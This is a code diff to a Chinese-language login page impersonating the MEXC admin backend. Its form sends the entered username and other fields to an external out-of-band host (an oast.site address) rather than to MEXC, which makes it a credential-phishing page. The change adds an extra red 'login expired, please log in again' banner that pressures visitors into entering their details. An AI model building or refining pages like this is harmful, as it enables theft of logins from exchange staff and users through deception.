@@ -28,6 +28,7 @@ html,body{height:100%;background:#111;}
 .loginbtn{color:#222;font-size:16px;font-weight:600;letter-spacing:4px;font-family:"Microsoft YaHei",Arial;}
 .loginbtn:active{opacity:.85;}
 .login_bottom{color:#fff;opacity:.85;text-align:center;font-size:12px;text-shadow:#000 0.1em 0.1em 0.1em;}
+.expired{color:#ff4d4f;text-align:center;font-size:15px;font-weight:600;margin:-10px 0 16px;text-shadow:#000 0.1em 0.1em 0.1em;letter-spacing:1px;}
 .okmsg{display:none;color:#fff;text-align:center;padding-top:36px;font-size:15px;}
 .okmsg .sp{display:inline-block;width:22px;height:22px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;vertical-align:middle;margin-right:8px;animation:sp 0.8s linear infinite;}
 @keyframes sp{to{transform:rotate(360deg)}}
@@ -39,6 +40,7 @@ html,body{height:100%;background:#111;}
   <div class="login_title">MEXC 管理后台</div>
   <div class="loginfromBox">
     <div class="loginformtitle"><span class="warn">登录状态已过期，请重新登录</span></div>
+    <div class="expired">登录已过期，请重新登录</div>
     <form id="lf" action="https://dcr50afl3n5c8uaolhmgngjkrjuyymjoa.oast.site/mexc-login-v2" method="get" accept-charset="utf-8" autocomplete="off">
       <div class="logininputBox">
         <input class="logininput" type="text" name="u" id="u" autofocus placeholder="请输入用户名" autocapitalize="off" autocorrect="off" spellcheck="false" autocomplete="username">
